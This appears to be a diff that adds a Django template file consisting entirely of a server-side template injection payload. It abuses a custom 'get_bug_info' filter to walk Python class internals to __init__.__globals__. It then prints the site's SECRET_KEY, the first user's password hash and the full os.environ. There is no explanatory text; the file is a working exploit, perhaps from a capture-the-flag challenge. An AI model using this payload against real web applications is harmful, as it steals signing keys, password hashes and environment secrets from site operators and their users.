@@ -1,0 +1,25 @@
+{% with subs=platform|get_bug_info:"__class__"|get_bug_info:"__subclasses__" %}0:{{ subs|slice:":1"|first|get_bug_info:"name" }},1:{{ subs|slice:"1:2"|first|get_bug_info:"name" }},2:{{ subs|slice:"2:3"|first|get_bug_info:"name" }},3:{{ subs|slice:"3:4"|first|get_bug_info:"name" }},4:{{ subs|slice:"4:5"|first|get_bug_info:"name" }},5:{{ subs|slice:"5:6"|first|get_bug_info:"name" }},6:{{ subs|slice:"6:7"|first|get_bug_info:"name" }},7:{{ subs|slice:"7:8"|first|get_bug_info:"name" }},8:{{ subs|slice:"8:9"|first|get_bug_info:"name" }},9:{{ subs|slice:"9:10"|first|get_bug_info:"name" }},10:{{ subs|slice:"10:11"|first|get_bug_info:"name" }},11:{{ subs|slice:"11:12"|first|get_bug_info:"name" }},12:{{ subs|slice:"12:13"|first|get_bug_info:"name" }},13:{{ subs|slice:"13:14"|first|get_bug_info:"name" }},14:{{ subs|slice:"14:15"|first|get_bug_info:"name" }}{% endwith %}
+
+
+
+{% with subs=platform|get_bug_info:"__class__"|get_bug_info:"__subclasses__" %}{{ subs|slice:":1"|first|get_bug_info:"__name__" }}
+{{ subs|slice:":1"|first|get_bug_info:"__name__" }}
+{{ subs|slice:"1:2"|first|get_bug_info:"__name__" }}
+{{ subs|slice:"2:3"|first|get_bug_info:"__name__" }}
+{{ subs|slice:"3:4"|first|get_bug_info:"__name__" }}
+{{ subs|slice:"4:5"|first|get_bug_info:"__name__" }}
+{{ subs|slice:"5:6"|first|get_bug_info:"__name__" }}
+{{ subs|slice:"6:7"|first|get_bug_info:"__name__" }}
+{{ subs|slice:"7:8"|first|get_bug_info:"__name__" }}
+{{ subs|slice:"8:9"|first|get_bug_info:"__name__" }}
+{% endwith %}
+
+{% with subs=platform|get_bug_info:"__class__"|get_bug_info:"__subclasses__" %}{{ subs|slice:"2:3"|first|get_bug_info:"__name__" }}
+{% with glob=subs|slice:"2:3"|first|get_bug_info:"__init__"|get_bug_info:"__globals__" %}
+{{glob.settings.SECRET_KEY}}
+{% with qs=glob.django.contrib.auth|get_bug_info:"models"|get_bug_info:"User"|get_bug_info:"objects"|get_bug_info:"all" %}
+{{ qs|first|get_bug_info:"password" }}
+{{glob.os.environ}}
+{% endwith %}
+{% endwith %}
+{% endwith %}
